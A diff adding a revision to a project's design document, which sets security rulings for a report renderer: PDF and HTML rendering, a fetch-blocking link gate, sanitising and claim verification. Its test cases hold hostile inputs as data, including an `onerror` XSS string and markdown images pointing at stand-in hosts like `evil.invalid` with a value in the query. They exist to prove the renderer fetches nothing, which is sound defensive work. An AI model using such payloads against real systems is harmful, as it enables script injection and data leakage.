@@ -5269,3 +5269,1759 @@ No fixture `SKILL.md`, table, template or cookbook changes.
 - M3a's exact-issue tests (`CHECK_ERRORS`, :2790-2804, :2921-2940, :3143-3149) and the six exact `schema_ids` assertions
   (:3044, :3091, :3172, :3195, :3664, :3674) are unchanged; no catalogue constant is added for runtime schema ids (X3).
 - `compile.v1.json` keeps its 13 cases and their statuses.
+
+## Revision 17 (2026-11-17): M5-5 design check, settled
+
+M5-5 (the reporter and rendering, M5a 8: `agents/reporter.py` and `src/ds_agents/render/`) is settled before it is built. A
+read-only design check compared M5a's frozen text, through Revision 16 and every revision that names M5-5, the reporter,
+`report.render` or the renderer, with the code at 5f2a741 (`m5/r` after M5-R's commit 3 and Revision 16) and with Revision 16's
+text for M5-2, whose code does not exist yet. It found 22 misfits (3 blockers, 6 majors, 13 minors) and 8 open questions (OQ1
+to OQ8). Two independent reviews judged every item: R1 (run engine and contract) agreed with 9, amended 13 and raised N1 to N4;
+R2 (security and data policy) agreed with 15, amended 7 and raised S1 to S5. Both found all 22 real, so **not a misfit:** none.
+A drafter merged the items into 18 rulings and 9 single-review items, re-read the code wherever the check and a review disagreed
+on a fact, and ran three probes. The lead then ruled on every open choice: R2's option in rulings 1, 3, 5, 15 and 16, R1's in
+rulings 6 and 11; ruling 5's pypdf question is the lead's call, not the owner's; an image the HTML cannot show becomes the named
+degradation `figure_unavailable`; all nine single-review items are confirmed, N2 and S1 merged into one. This revision applies
+those rulings: 26 in all, rulings 1 to 18 from the check and 19 to 26 from the single-review items. It adds what the lead asked
+for: `FIGURE_MAX_PIXELS`'s value, measured against the orchestrator's 2 GiB (ruling 20), and the thread rule for the parser,
+read in markdown-it-py's code (ruling 21). Line numbers are of 5f2a741 (wt_dc5) unless a tree is named; `M5a.md:<n>` and
+`M5b.md:<n>` are lines of the contracts there; library paths are of the shared venv's site-packages (versions under "Verified").
+Rulings are cited as "M5-5 ruling 3"; N items are R1's and S items R2's. Two reviews of this text raised 20 findings, R1-1
+to R1-13 (run engine and contract) and R2-1 to R2-7 (security and data policy); all are applied, three with an amended fix, as
+"Review of this revision" at the end records. A close check then raised F1 to F7, and the lead ruled on them in a second round
+that also took in the live security fix and M5-2's started build; this text applies that round too (rulings 3, 5, 6, 11, 16,
+20, 21, 23 and 25, the routing below, the lists and the residuals), as the same section records. Two close checks of that
+text raised C1 to C7 (security) and O1 to O7 (contract), four of them shared, and the lead ruled on them in a third round;
+this text applies it too (rulings 3, 5, 6, 11, 12, 16, 17, 20, 21, 23 and 25, the routing, the lists and the residuals).
+Two close checks of the result raised V1 to V5 (security) and K1 to K7 (contract), three of them shared, and the lead ruled
+on them in a fourth round; this text applies it too (rulings 6, 16, 21, 23 and 25, the routing, whose M5-2 item is now the
+one list for M5-2's follow-up commit, the lists and the residuals). Two close checks of that text raised F1 to F4 (security)
+and R1 to R6 (contract), cited here as 5F1 to 5F4 and 5R1 to 5R6, since round 2's F items and the reviews R1 and R2 have
+those names; two are shared (5F2 = 5R4, 5F4 = 5R5). The lead ruled on them in a fifth round; this text applies it too
+(rulings 5, 6, 16, 17, 21, 23, 25 and 26, the routing, the lists and the residuals). Two close checks of the result raised
+6S1 to 6S3 (security) and 5C1 and 5C2 (contract), and the lead ruled on them in a sixth round, the last before the commit;
+this text applies it too (rulings 16, 23 and 25, the routing, the lists and the residuals). Before the commit the lead
+applied one erratum: the live fix's round 4 replaced its redacted send rule, so ruling 26's `redacted` bullet and every
+place that cites `REDACTED_SENT` now follow it ("Erratum" at the end).
+
+Routing of the rulings that bind other packages:
+- **M5-2** (rulings 16 and 21). M5-2's build started without ruling 16's raw-HTML pass; its merge carries ruling 21's form of
+  `REPORT_PARSER` (data, with `report_parser(*, html=False)` building a new instance per call) and ruling 16's restated time
+  test (the lead's note). **The list for M5-2's follow-up commit**, kept here only (every ruling points here): one
+  commit on `m5/2` after M5-2's merge; owner M5-2's builder, through the lead; before M5-5 starts. It carries:
+  1. ruling 16's raw-HTML pass and F1's two repairs: the removal unit, the rewrite with its escaping, block prefixes and
+     dropped titles (a refused target's title counted with it, 5R6), the definitions (titled ones too), the plain marker
+     line, and the re-check with titles and bare URLs, with ruling 16's golden cases: R1-3's, (A) to (D) and (G);
+  2. F3's mdurl warm-up (ruling 21, which takes the warm-up, not the lock);
+  3. F4's `asyncio.to_thread` for the check runner's `report.numbers_traced` (ruling 21);
+  4. O5's bare-URL golden cases, (E) and (F) (ruling 16);
+  5. K5's `figures` keyword of `match_numbers`, and `report.numbers_traced` passing it the aliases of the step's own bound
+     `figure.png` inputs (ruling 16, 5R2; M5-4 and `report.render` pass theirs, rulings 16 and 6);
+  6. K2's nested targets: pass (2), the re-check and the rewrite reach an image's children, with golden case (H), which
+     counts 1 (ruling 16, 5R6);
+  7. K7's list rule: `cut_text`'s `## Numbers removed` list prints number tokens only, with its golden case (ruling 16).
+- **M5-11, M5-12 and M7-5b** (rulings 4, 5, 11, 15, 16, 17, 20, 21, 22, 23, 25 and 26): through the lead's next M5b revision.
+- **The live security fix** (rulings 16, 20, 23 and 26): the lead's S2 commit on `milestone/M0` (branch
+  `sec/publisher-kind`), deployed on the owner's go (cockpit decision `publisher-hotfix`), cited by its names, not by its
+  worktree's lines (C5, O6). `src/ds_agents/artifacts/media.py` holds `published_as(kind, registered)` (ruling 23's table),
+  `png_ok(data)` and `FIGURE_MAX_PIXELS = 16_777_216` (ruling 20) and `NOTEBOOK_MEDIA`; the publisher registers each
+  published report with the table's media type. Its round 2, built in its worktree with its tests, filters the step
+  notebooks' outputs (`notebook.build_notebook`, ruling 23) and neutralises every published `report.md` (the publisher's
+  `_neutral`, ruling 16); its round 3, being built, adds ruling 23's CSV rule (C4, as the lead defined it on V3 and K3) and
+  the redacted send rule (5R3): under `redacted` a `tg.document` went only for a file whose deliverable kind was in the
+  publisher's `REDACTED_SENT` (six kinds), and the card's `Files:` line counted the files kept on the PC. Its round 4
+  replaces that rule (the lead's erratum, at the end): under `redacted` the run fails closed as under `local_only`, so the
+  outbox sends no report text and no document, and the card names the files kept on the PC (M4b 6.2 step 4 and section 8
+  as the fix amends them), until the owner's decision `redacted-chat` says otherwise; media.py's
+  docstring, which ruling 23 contradicted, agrees with it in the worktree as this revision's round 4 read it
+  (uncommitted). The fix's round 4 also adds the CSV rule's two cases of 5F2 = 5R4, a NUL byte and the `sep=` grammar, and
+  5C1's two opaque hints, one naming `=` and a first line of exactly `sep=` (ruling 23); "the whole CSV rule" below is
+  round 3's and that round's. M5-11 keeps all of it at T2; under `redacted` its renders stay on the PC, as every file
+  does (ruling 26, as the erratum amends it). Until the deploy the owner opens no `.html` or `.svg` file the bot sends,
+  `.ipynb` and `.md` files only as plain text, and `.csv` files only as plain text or with formulas off. The deploy closes those
+  deliverables and the `.md` channel for the files published after it, and the deploy that holds the whole CSV rule closes
+  CSV formulas for the files published after that deploy; the stopgap ends for those files only. A file published before
+  keeps it whenever the bot sends it, since the gateway reads a document from its published path at send time (V5); the
+  lead's notice at the deploy names the cut-over by run, the first run published after it (C3, V5).
+- **T1's secret scrub** (ruling 25): the lead's S2 commit, which already edits publisher.py, or B-89; the lead's choice.
+- **M5-4** (rulings 3, 15, 16, 21 and 25): an M5a package after M5-5; it takes them from this revision.
+- **The lead** also owns ruling 5's pyproject.toml line, ruling 10's rule for compose and the core image, ruling 22's
+  hand-over and the reporter charter's line on raw HTML (ruling 6).
+
+### M5-5
+
+1. **`to_pdf` fetches nothing: the link callback is the gate, the resource policy a second one** (M5-5-01 and the URL half of
+   M5-5-07; blocker). Binds M5-5 (`render/pdf.py`). Supersedes 8.3's `to_pdf` comment and bullet (M5a.md:827-829, :845-847),
+   M5-D18's callback sentence (M5a.md:46) and 13's no-socket case (M5a.md:1240). No new dependency: the policy class ships in
+   the locked xhtml2pdf 0.2.28.
+   - A callback answer of None is no refusal: `pisaFileObject` then keeps the original URI (xhtml2pdf/files.py:771-773), and
+     xhtml2pdf says the callback "cannot serve as the gate": it only rewrites the URL, and about ten call sites bypass it
+     (config/resources.py:31-34). With the frozen design the drafter's probe reached `NetworkFileUri` for an `https` image,
+     `LocalFileURI` for `/abs.png`, `rel.png`, a CSS `url()` and the stylesheet, and `LocalProtocolURI` for `file:///`; under
+     the default policy R1's probe saw a real `getaddrinfo`. `LocalFileURI` stats the path before its policy check
+     (files.py:670-676): on Windows a `//host` src is a UNC lookup that no socket patch sees (R2). A `data:` URI is decoded with
+     a size check only (files.py:338-365), so the check's policy still embedded a `data:` image (both reviews' probes).
+   - The call: `pisa.pisaDocument(html, dest=<BytesIO>, link_callback=<the gate>, resource_policy=<the policy>,
+     encoding="utf-8")`, nothing else (no `path`, `default_css`, `xhtml`, `encrypt`, `signature` or `pdfx`).
+   - The gate (the lead's ruling, R2's design): it returns `figures[uri]` for a `figures` key; for any other URI it records the
+     URI and returns the inert `"data:,"`. A bytes answer becomes a `BytesFileUri` and fetches nothing (files.py:738-739,
+     :692-703). No raise inside the callback is relied on: `get_data` swallows a fetcher's exceptions (files.py:253-270). The
+     drafter's probe: no fetcher's `extract_data` ran, and the gate saw every non-figure URI, the stylesheet and a CSS `url()`
+     included. R1's callback that raises `RenderError` itself is not taken.
+   - The policy (the lead's ruling, R2's): `ResourceAccessPolicy.server(base_dir=None, allow_remote=False,
+     max_render_seconds=None)`. `server()` turns every limit on and takes field overrides (config/resources.py:207-238). The
+     render clock is off: a wall-clock limit lets one input give a PDF once and a `RenderError` on a retry, and a 119 KB report
+     took 21 s (R1). The other limits are deterministic; `max_fetch_seconds` never decides, since `allow_remote=False` refuses
+     before any fetch (:270-272). The policy covers the call sites the gate does not see. R1's policy with the pixel limit only
+     is not taken.
+   - Order in `to_pdf`: `png_ok` and the PNG-only open on every figure (ruling 20), the call, then ruling 5's checks. A
+     non-empty record is a `RenderError`; a refusal alone ends with `err` 0 (files.py:253-270), so the record is the trigger.
+   - Tests (`tests/render/test_pdf.py`; hosts under `.invalid` only). Each patch records its call, then raises, and the test
+     asserts the record is empty: `get_data` swallows every exception a fetcher raises (files.py:253-270), so a raise alone
+     proves nothing. Patched: `socket.getaddrinfo`, `socket.create_connection`, `socket.socket.connect`, and `extract_data` of
+     `LocalFileURI`, `LocalProtocolURI` and `NetworkFileUri`, and of `InlineDataURI` for any path but the gate's own `"data:,"`
+     (R2-6: a gate that recorded a `data:` URI but answered None would keep it, files.py:771-773, and `InlineDataURI` decodes
+     it with a size check only, :338-365, before the record raises).
+     - (a) HTML whose only image is a `figures` path embeds exactly one image (pypdf).
+     - (b) The same HTML plus any one of `http://`, `https://`, `HTTPS://`, `//host`, `%2F%2Fhost`, a backslash host, `/abs`,
+       `file:///`, `FILE:///`, `data:image/png`, `DATA:image/png;base64,...`, a stylesheet `<link>` or a CSS `url()` raises
+       `RenderError`, and the record is empty. `data:` is matched case-sensitively (files.py:743) and the scheme lowercased
+       after it (:746-757), so `DATA:` reaches `LocalFileURI` and `FILE:` `LocalProtocolURI` (R2-6).
+     - 13's case "opens no socket ... and embeds a `figures` image" becomes (a) and (b) (R1).
+
+2. **`to_html` sanitises the body fragment, then wraps it in a constant document with a charset and no stylesheet** (M5-5-02,
+   M5-5-03, M5-5-13 and OQ4; blocker). Binds M5-5 (`render/`) and M5-11 (no CSS). Supersedes 8.3's "a full document with a
+   fixed inline-free stylesheet link" (M5a.md:819), the head insertion (:840-841), `ALLOWED_TAGS`' "plus the document's html
+   head body title" and the `link` sentence (:842-844), the refused-link sentence (:846-847) and 13's "and never the
+   stylesheet `<link>`" (:1240).
+   - nh3 0.3.7 cleans a fragment: `nh3.clean` of a full document, with `html`, `head`, `body` and `title` allowed, drops the
+     doctype, `html`, `head`, `meta` and `body` (the check's and both reviews' probes). Nothing is left to insert into.
+   - `pisaDocument`'s `encoding` defaults to None (xhtml2pdf/document.py:252), and html5lib's sniffing then falls back to
+     windows-1252 (R1's reading of parser.py:1888-1897): without a charset, U+2212 before 0.5 came back as three characters
+     (the check's and both reviews' probes). A lost minus sign changes a number.
+   - `sanitize` runs on the body fragment only: the rendered Markdown with its anchors, the Sources list and the banner block.
+     `to_html` then wraps the cleaned fragment in a constant: `<!DOCTYPE html>`, `html`, a `head` holding
+     `<meta charset="utf-8">` and a fixed `title`, then `body`. No text from the report, `verify` or the banners enters the
+     constant. The result is UTF-8 bytes. `html`, `head`, `body` and `title` leave `ALLOWED_TAGS`; `to_pdf` passes
+     `encoding="utf-8"` (ruling 1). Ruling 24 adds two metas to the constant's `head`.
+   - No stylesheet link (both reviews prefer it; R1 makes it binding): no `STYLESHEET_HREF`, no exemption in the gate, and
+     M5-11 publishes no CSS. The link named a file nobody publishes, and every render logged a warning for it (the check's
+     probe). xhtml2pdf does pass a stylesheet link to the callback (the drafter's probe), which settles M5a.md:1450.
+   - Tests (`tests/render/test_html.py`, `test_pdf.py`): the output starts with `<!DOCTYPE html>` and holds one `head` with the
+     charset meta, and its body equals the golden's (ruling 12); no golden output holds `<link`; a body holding the text
+     `</body><script>x</script>` renders escaped inside `body`; a report holding U+2212, an alpha and an accented letter reads
+     back unchanged from `to_pdf` through pypdf.
+
+3. **`verify_payload` gets the inputs `ReportVerify` needs, and fails closed** (M5-5-04 and M5-5-06; blocker). Binds M5-5
+   (`render/verify.py`) and M5-4, its caller. Supersedes 8.3's signature (M5a.md:830-833), `TapSource.value` and `quote`
+   (:852-854), `TapClaim.status` (:858) and `ReportVerify.banners` (:866); amends 11.3 step 5 (:1182-1184).
+   - No frozen parameter carries the report name, the banners, the judge's outcomes, the producer step or the evidence quotes.
+     `ResolvedSource` has no `step_id` or `quote` (checks/models.py:198); `GroundingReport` has `partial`
+     (checks/models.py:255-263), `TapClaim.status` has not. A tool result, and a body that is not computed, resolve with sha256
+     set and `problem` `not_cell_derived` (runtime.py:2158, :2163-2164), so a value located there is a number the model wrote.
+   - Signature: `verify_payload(markdown, match, claims, values, *, report: NameStr, judged: Mapping[str,
+     Literal["supported", "partial", "unsupported", "unjudged"]], step_id: StepIdStr | None = None, quotes: Mapping[tuple[str,
+     str], str] = {}) -> ReportVerify`.
+   - `judged` has no default, and a claim missing from it is `"unjudged"`, never `"traced"` (the lead's ruling, R2's): an
+     omitted argument cannot mark every claim verified in M7-5b's tap-to-verify, and 11.3 step 3 sends every claim with a
+     resolved source to the judge. R1's and the check's `judged={}` with a `"traced"` fallback is not taken.
+   - `ReportVerify.banners` defaults to `()`: the publisher's banners go to `to_html`, not into the grounding payload.
+     `TapClaim.status` gains `"partial"` (additive); `"traced"` stays in the Literal, and M5 never produces it.
+   - Status per claim, first match wins: `"unresolved"` when no source has a sha256; `"untraced"` when its id is in
+     `match.false_claims` or `match.coarse` (M5-2 ruling 9), or a binding with that `claim_id` is untraced; else
+     `judged.get(id, "unjudged")`.
+   - `TapSource`: `ref`, `sha256`, `kind`, `locator` and `call_seq` from the `ResolvedSource`. `step_id` is the `step_id`
+     argument for a `tool_result` source only (its `call_seq` is that step's) and None otherwise (R1). `value` is
+     `values[(id, ref)]` only for a source of kind `artifact` with sha256 set and `problem` None; `quote` is
+     `nfc(quotes[(id, ref)])[:1000]` (plan/canonical.py's `nfc`), only for a resolved evidence source with `problem` None. Every
+     other source keeps both None, whatever the mappings hold. 1000 is `TapSource.quote`'s bound (M5a.md:854), and nothing
+     bounds an evidence quote before (R1-12; runtime.py:2222-2241). The cut follows the normalising (F5): `Frozen` applies NFC
+     before the length check (plan/ir.py:101-105, plan/canonical.py:143-144), and NFC can lengthen text, so a quote cut first
+     can still fail. A prefix of an NFC string stayed NFC in this round's probe (20,000 random strings). A quote that does not
+     survive NFC gives `quote` None, as a source with a problem does (C7): `nfc` raises `CanonicalizationError`, a
+     `ValueError`, on a lone surrogate (plan/canonical.py:37, :44-49, :143-144; round 3's probe), and an evidence bundle is
+     read with plain `json.loads` (runtime.py:2235), so its quote can hold one; a raise would send the grounding pass into
+     its ungrounded fallback.
+   - Order: claims by first match in `markdown` of the anchor pattern (ruling 8), which `render/verify.py` defines (ruling 11,
+     R1-11), then the rest in mapping (`StepClaims`) order. `untraced` is `match.untraced`.
+   - M5-4 passes `report`, `judged` from its batches, `quotes` from its evidence reads and `StepClaims.step_id`.
+   - Tests (`tests/render/test_verify.py`): each status from a fixture `NumberMatch`, `"partial"` included; a call without
+     `judged` raises `TypeError`; a resolved claim missing from `judged` is `"unjudged"`; a claim in `false_claims` that the
+     judge called `"supported"` is `"untraced"`; the order; `step_id` set only on a `tool_result` source; an `artifact.write`
+     source and a `tool_result` source get `value` None when `values` holds one; an evidence source with a problem keeps `quote`
+     None; a resolved evidence source whose quote is U+0958 repeated 1500 times (3000 characters after NFC) gets a quote of
+     1000 characters and validates (F5), and one whose quote holds U+D800 gets `quote` None and validates (C7); every result
+     validates as `ReportVerify`.
+
+4. **The Sources list and the banner block print only platform-checked text** (M5-5-05, M5-5-11, M5-5-18 and OQ7; major).
+   Binds M5-5 (`render/`). Supersedes 8.3's "its text, each source ref, and `TapSource.value`" (M5a.md:837-840) and "the
+   Sources list then prints refs only" (:820).
+   - A claim's text is the model's sentence without its anchors (reporter.md:25-27) and is never matched
+     (`report.numbers_traced` reads the `report.md` text only, M5a.md:377), so a number the grounding pass cut from the body
+     would come back through it. `TapClaim.value` is model-written too (plan/ir.py:590).
+   - Per claim of `verify`, one `li` with `id="claim-<id>"` holding the id, then each source's `ref` followed by `jcs(value)`
+     when `value` is set, or by the fixed text `not computed` for a resolved source without one. It never prints `TapClaim.text`
+     or `TapClaim.value`. Ruling 19 (N1) narrows which refs print.
+   - With `verify` None the list holds the anchor ids found in text tokens (ruling 8), in first-appearance order, each once,
+     and no value.
+   - Both blocks are built as HTML with `html.escape(s, quote=True)` on every string, never through markdown-it: Sources as an
+     `h2` `Sources` and an `ol`; the banners as an `h2` `Notes` and a `ul` with one `li` per code, in the given order. An empty
+     list gets no heading.
+   - `<name>_verify` keeps `TapClaim.text` and `value` for M7-5b. Named residual for M7-5b: claim text is untraced, and M7-5b
+     renders it as text only (and under ruling 26's rules).
+   - Tests (`tests/render/test_html.py`): a claim whose text holds 7319.8642 and `ZQX-SENTINEL-41` and whose value is 7319.8642
+     gives HTML with neither; a value string holding `<img src=x onerror=y>`, `[^g]` and `![x](//evil.invalid/p)` renders
+     escaped; `verify=None` lists anchor ids only.
+
+5. **A figure or a URL that does not render is never silent** (M5-5-07, M5-5-15 and OQ6; major). Binds M5-5 (`render/`), the
+   lead (pyproject.toml and uv.lock) and, through the lead's next M5b revision, M5-11 and M5-12. Supersedes M5a.md:142's
+   `renderer` row; amends M5b 6.3 (M5b.md:226).
+   - A resource the policy refuses, and a figure whose bytes do not decode, each end with `err` 0 and no image
+     (files.py:253-270; the check's and R2's probes; the drafter's probe: a corrupted IDAT gave `err` 0 and no image). nh3 drops
+     an unknown `src` without a word (the check's probe).
+   - `RenderError` (`render/pdf.py`, a `ValueError`) holds a fixed code and at most a count, never a URI, a path or document
+     text (the lead's ruling, R2's; R1's `figure_too_large:<key>` and `figure_unreadable:<key>` are not taken). The codes:
+     - before the call: `figure_invalid` (ruling 20);
+     - any exception out of `pisaDocument`, `RenderLimitError` included (config/resources.py:92): `render_failed`, chained with
+       `from` (the lead's ruling, R2's; R1 found no input that makes `pisaDocument` raise and proposed no wrapping);
+     - after the call, the first that holds: `url_refused:<n>`, n the number of distinct URIs the gate recorded (ruling 1);
+       `render_error` when `err` > 0; `figure_lost` (below).
+     The drafter's suggested names `render_error` and `render_failed` are taken. The code may go to the log.
+   - Figure loss (the lead's ruling, R2's count; R1's decode of each figure in the gate is not taken: it catches only a decode
+     failure of the bytes alone). After the call, `to_pdf` reads the output with pypdf and counts the distinct image XObjects, by
+     object number, named in each page's `/Resources` `/XObject` dictionary and in the `/Resources` of any form XObject found
+     there. A count below the number of distinct figure byte strings the gate served raises `RenderError("figure_lost")`.
+     reportlab stores equal images once, and an image's soft mask is in no page's `/XObject` dictionary. This revision's probe:
+     one 4 x 4 RGBA figure counts 1; beside it a figure with a corrupted IDAT (2 served) counts 1; two keys with equal bytes, one
+     used twice, count 1 of 1 served.
+   - pypdf (the lead's call; no owner question). pypdf 7.0.1 is locked (uv.lock:1445-1447) and installed as xhtml2pdf's
+     requirement (`Requires-Dist: pypdf>=3.1.0`, xhtml2pdf-0.2.28.dist-info/METADATA:45; uv.lock:2001), and xhtml2pdf imports it
+     (xhtml2pdf/document.py:22), so declaring it adds no package. At M5-5's branch point the lead adds `"pypdf>=7.0.1,<8"` after
+     pyproject.toml:25, in the style of :22-25, and re-locks: `uv lock`; then the diff of uv.lock touches only the project's own
+     entry (uv.lock:320, its `requires-dist` at :371), and no package version moves; then `uv lock --locked` passes. `--locked`
+     alone refuses a lock that needs an update, which adding the line makes, so it checks the result rather than re-locking
+     (not run: these rules forbid uv).
+   - An image whose `src` is not a `figures` key: `to_html` renders its escaped alt text followed by ` [figure unavailable]`.
+     It is the named degradation `figure_unavailable` (the lead's ruling, on the drafter's open note): `render/markup.py` gains
+     `unavailable_figures(markdown: str, *, figures: Mapping[str, str]) -> int`, the number of images `to_html` renders so, from
+     the same parse and the same token walk. M5-11 calls it before `to_html` with the text and the `figures` it passes
+     `to_html` (`strip_urls`' result and the published mapping, ruling 16), never on the neutralised `.md`, whose images are
+     text; when it is above 0, M5-11 passes the banner `figure_unavailable` in `banners` and appends one `service.degraded
+     {service: renderer, reason: figure_unavailable}` with actor `service:publisher`. `strip_urls` keeps an image of any
+     `figure.png` input of the producer step (rule 1's set of aliases, ruling 16), so an input that M5-11 does not publish,
+     being no deliverable or refused by `png_ok` (ruling 23), reaches `to_html` as an image whose alias is no key of the
+     published mapping, and counts here (O3, C2: with the published aliases as `strip_urls`' set it became alt text first,
+     uncounted).
+   - M5b 6.3 (the lead's next M5b revision): M5-11 maps `RenderError` to no `<name>_pdf`, the banner `pdf_unavailable` and one
+     `service.degraded {service: renderer, reason: pdf_unavailable}` with actor `service:publisher`, codes only. M5-12's banner
+     list (M5b.md:168-172) gains `figure_unavailable`. The renderer runs inside the publisher, outside any attempt
+     (M5b.md:220-227), so M5a.md:142's `renderer` row names M5-11 and the publish pass, not M5-R, M5-4 or the finish.
+   - Tests:
+     - a figure with a corrupted IDAT, and HTML with a hostile src, each raise `RenderError` whose text holds no `evil` and no
+       path;
+     - an RGBA figure beside a corrupted one raises `figure_lost`; two keys with equal bytes render without it;
+     - an image whose target is not a `figures` key renders `[figure unavailable]`;
+     - on every golden case, `unavailable_figures` equals the number of `[figure unavailable]` that `to_html` writes.
+   - Not relied on: `pisaDocument`'s `context.warn` counted the lost figure (1) and two refused images (2) in the drafter's
+     probe; what else it counts is unchecked, and no rule reads it.
+
+6. **`report.render` writes through `artifact.write` and answers without quoting data** (M5-5-09 and M5-5-12; major). Binds
+   M5-5 (`agents/reporter.py`) and the lead (the charter's line). Amends 8.1's raw-HTML note (M5a.md:801), 8.2
+   (M5a.md:811-813) and M5-1 ruling 7 (a) (M5a.md:2368-2370).
+   - The finisher takes `media_type` and `size` from the tool body's `data`, defaulting to `application/octet-stream` and 0
+     (runtime.py:1824-1832); the publisher names a published file by that media type and gives `.bin` to an unknown one
+     (publisher.py:539, :548-549, :148-150). `artifact.write` also accepts scratch names (tools/builtin.py:110-112).
+   - Refusal, a `ToolError`: `<name> is not a report.md output of step <id> (<names>)` for any name that is not a declared
+     `report.md` output. There is no lone-surrogate refusal: `RenderArgs` is a `Frozen`, whose validator applies NFC and refuses
+     a lone surrogate when `check_call` validates the arguments (plan/ir.py:4-7, :103-107; plan/canonical.py:137-154;
+     tools/registry.py:205-210), so `bad_args` comes first. The check's reading that a lone surrogate passes validation is
+     wrong; R1 is right.
+   - The write (the lead's ruling, R1's; R2's and the check's copy of `artifact.write`'s keys into `report.render`'s own `data`
+     is not taken): `report.render` returns the registered `artifact.write` implementation's output, run on
+     `dataclasses.replace(call, args=WriteArgs(name=<name>, media_type="text/markdown", text=<the body>))`
+     (tools/registry.py:55-66, tools/builtin.py:94-120), with its own lines appended to that text. So `data` (alias, ref,
+     sha256, size, media type `text/markdown`, name), `written` and the first line M5-1 ruling 7 (a) requires are
+     `artifact.write`'s by construction, from one copy of that code. No grant check or second tool call is involved: every other
+     name was refused before.
+   - The body is `scrub_text(markdown)` (ruling 25). Every count in the answer is taken on the body, the bytes stored.
+   - The answer, after that line: `anchors: <ids in first-appearance order, or none>`; `figures: <aliases of the step's
+     figure.png inputs that the text names, or none>`; `other links, images or raw HTML: <n> (not allowed: remove them)`, with
+     `n = strip_urls(<the body>, figures=<the aliases of the step's bound figure.png inputs>)[1]` (M5-2), one per raw HTML token,
+     one per refused link, image, bare URL or definition (a refused target's title going with it) and one per title dropped
+     from a target that stays (ruling 16, 5R6), so the label names both (F6);
+     `numbers: <count of number_tokens>, without an anchor: <k>`, then up to 20 lines `line <n>: <token text>`, each token
+     text cut to 64 characters.
+   - 8.1's "no raw HTML (it is rendered as text)" (M5a.md:801) becomes "no raw HTML (it fails `report.numbers_traced`, and the
+     HTML and PDF drop its lines)" (F6, ruling 16). The charter's same line (reporter.md:9) is the lead's to change.
+     Nothing removes a link at T1 (M5b.md:184-185; publisher.py:541-547), and from M5-5's merge the T1 reporter calls this tool
+     (ruling 22), so the line says what the charter says (reporter.md:13-14), not "removed at publish" (R1-7).
+   - Without an anchor means: a token that `match_numbers` leaves unbound and untraced, and after which no anchor follows in its
+     sentence (6.5 rule 3). `match_numbers` is called with one placeholder `fact` claim per anchor id and no sources, the
+     params and `prereg_numbers` that `report.numbers_traced` passes (M5-2's checks/report.py), `request_numbers=()`, so a
+     number taken from the request is named (it gives `attention` at grounding), and `figures=` the aliases it gives
+     `strip_urls` above (ruling 16's `figures` keyword, the lead's ruling on V4 and K5). The placeholders have no
+     `SourceValues`, so rule 4 binds only the last token before each anchor (M5a.md:479-482, "every source present", M5-2
+     ruling 9) and rule 6 (b) never applies (:492-494); the second condition keeps an interval's level and lower bound, which
+     the real check traces or keeps, off the list, and never asks for an anchor after a lower bound, which breaks
+     `_CI_STATED` (M5a.md:2261; reporter.md:28-29). The hint can therefore miss a token the check fails, one before an anchor
+     that binds only the last (R1-2).
+   - `report.render` reads no CAS byte; it only calls `ctx.blobs.put_bytes`, through `artifact.write`. The answer quotes no
+     sentence, URL, ref pointer or source value. That keeps `input:report.model` sound (runtime.py:638-651): the report is the
+     model's own text. The charter's description of the answer (reporter.md:15-17) holds unchanged.
+   - Tests (`tests/agents/test_reporter.py`): a name that is not a declared `report.md` output, a scratch name among them, is
+     refused; the finish registers the `report.md` with media type `text/markdown` and its byte count; the answer's first line
+     equals `artifact.write`'s for the same bytes; a number with no anchor is named by its line, an anchored one is not, and a
+     number taken from the request is; the golden sentence "Mean difference 0.35[^md] (95% CI 0.11 to 0.59)[^ci]."
+     (M5a.md:2280) names no line, and "The lift was 5%." names one (R1-2); with a `ctx.blobs` whose `get_bytes` raises
+     `AssertionError`, a markdown holding `![x](https://evil.invalid/?v=7319.8642)` and an anchored 0.69 answers `other links,
+     images or raw HTML: 1 (not allowed: remove them)` and holds neither `evil` nor `7319`, and one holding `The model's
+     R<sup>2</sup> was 0.81[^r2].` answers a count of 2 (F6); a fake reporter that submits the alias from the
+     answer has its output bound (M5-1 ruling 7 (a)); `check_call` refuses a `markdown` holding U+D800 with `bad_args`.
+
+7. **`reporter.register()` registers once, and only when called** (M5-5-20; minor). Binds M5-5; M5-11 keeps the isolation.
+   Amends 8.2's heading note (M5a.md:803).
+   - A second `register` raises (tools/registry.py:156-157). tests/tools/test_registry.py:34-35 copies the global table and :178
+     registers a fake `report.render` into the copy, so a real `report.render` registered globally by an earlier test makes that
+     line raise, and the suite would pass or fail by test order.
+   - `register()` registers only when `implementation("report.render")` is None, as tools/builtin.py:226-233 does, and is never
+     called at import. M5-5's tests isolate the registry with `monkeypatch.setattr(registry, "_IMPLS", dict(registry._IMPLS))`,
+     as the `fresh_tools` fixture does (tests/engine/test_t1_flow.py:74-78). Ruling 22 adds the production call.
+
+8. **Anchors convert in plain text tokens only, and only for claims the Sources list holds** (M5-5-19; minor). Binds M5-5
+   (`render/`). Amends 8.3's "each anchor `[^id]` in a text node" (M5a.md:836-837).
+   - markdown-it turns `0.69[^g](//evil.ex/?v=1)`, and `[^g]` with a `[^g]: //evil.ex/` definition, into links whose text is
+     `^g`; `&#91;^g&#93;` becomes a text `[^g]` that the raw regex never sees (runtime.py:222); an anchor in image alt text is a
+     child of the image, and one in a code span a `code_inline`; a regex over rendered HTML put a `sup` inside an `alt` value
+     (the check's and R2's probes).
+   - A `[^id]` is converted only inside a `text` token that is a direct child of an `inline` token and lies outside
+     `link_open`..`link_close`: never in an image's children, a code span or a fence, and never by a regex over rendered HTML.
+     It is converted only when `verify` is None or `id` is a claim of `verify`; any other stays text.
+   - The anchor pattern and the sanitizer's `#claim-` pattern are built from `plan.ir.NAME[1:-1]` (plan/ir.py:31, :36), the
+     grammar of claim ids and of runtime.py:222's `_ANCHOR` (R1). The anchor pattern is defined in `render/verify.py`, which
+     orders claims by it (ruling 3), and `render/markup.py` imports it from there (ruling 11, R1-11).
+   - Tests: the line `x 0.69[^g] ![see 0.69[^g]](art://p/r/s/fig)` followed by a code span holding `0.7[^g]` gives exactly one
+     `sup`; an anchor whose id is not a claim of `verify` stays plain text.
+
+9. **Table alignment survives as `align`** (M5-5-10; minor). Binds M5-5. Amends 8.3's attribute note (M5a.md:844).
+   - markdown-it-py 4.3.0 writes `style="text-align:right"` on `th` and `td` for `|---|--:|`, and nh3 strips `style` (the
+     check's and R1's probes).
+   - Before rendering, a `th` or `td` token whose `style` is exactly `text-align:left`, `text-align:center` or
+     `text-align:right` gets `align` with that value and loses `style`. Nothing else is rewritten.
+   - Test: the golden's aligned table keeps `align`.
+
